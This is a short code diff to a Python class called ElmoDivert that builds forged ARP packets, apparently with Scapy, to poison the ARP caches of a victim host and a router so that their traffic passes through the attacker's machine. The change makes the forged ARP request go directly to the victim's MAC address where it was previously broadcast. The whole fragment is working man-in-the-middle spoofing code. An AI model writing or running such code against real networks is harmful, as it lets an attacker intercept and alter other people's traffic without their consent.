@@ -513,9 +513,9 @@ class ElmoDivert:
                 op=2, psrc=self.gateway_ip, hwsrc=self.my_mac,
                 hwdst=self.victim_mac, pdst=self.victim_ip
             )
-            self._to_victim_broadcast = Ether(dst='FF:FF:FF:FF:FF:FF') / ARP(
+            self._to_victim_broadcast = Ether(dst=self.victim_mac) / ARP(
                 op=1, psrc=self.gateway_ip, hwsrc=self.my_mac,
-                hwdst='FF:FF:FF:FF:FF:FF', pdst=self.victim_ip
+                hwdst=self.victim_mac, pdst=self.victim_ip
             )
             self._to_router = Ether(dst=self.router_mac) / ARP(
                 op=2, psrc=self.victim_ip, hwsrc=self.my_mac,
